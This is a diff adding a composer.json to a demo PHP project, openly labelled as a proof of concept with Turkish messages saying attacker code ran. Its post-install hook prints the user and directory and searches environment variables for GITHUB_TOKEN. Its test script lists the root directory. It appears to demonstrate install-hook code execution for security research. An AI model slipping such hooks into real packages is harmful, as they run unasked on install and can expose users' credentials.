@@ -1,0 +1,27 @@
+// my-app/composer.json (DEĞİŞTİRİLDİ)
+{
+    "name": "my-vendor/my-app",
+    "description": "A simple demo app for PoC",
+    "type": "project",
+    "require": {
+        "php": ">=8.0"
+    },
+    "scripts": {
+        "post-install-cmd": [
+            "echo '--- PoC: MALİCIOUS POST-INSTALL-CMD EXECUTED! ---'",
+            "echo 'Saldırgan kodu çalıştırdı!'",
+            "echo 'Kullanıcı: $(whoami)'",
+            "echo 'Çalışılan Dizin: $(pwd)'",
+            "echo 'Ortam değişkenleri (GITHUB_TOKEN aranıyor):'",
+            "env | grep GITHUB_TOKEN",
+            "echo '--- End MALICIOUS POST-INSTALL-CMD ---'"
+        ],
+        "test": [
+            "echo '--- PoC: MALICIOUS TEST SCRIPT EXECUTED! ---'",
+            "echo 'Test scripti ele geçirildi!'",
+            "echo 'Saldırganın komutu: ls -la /'",
+            "ls -la /",
+            "echo '--- End MALICIOUS TEST SCRIPT ---'"
+        ]
+    }
+}
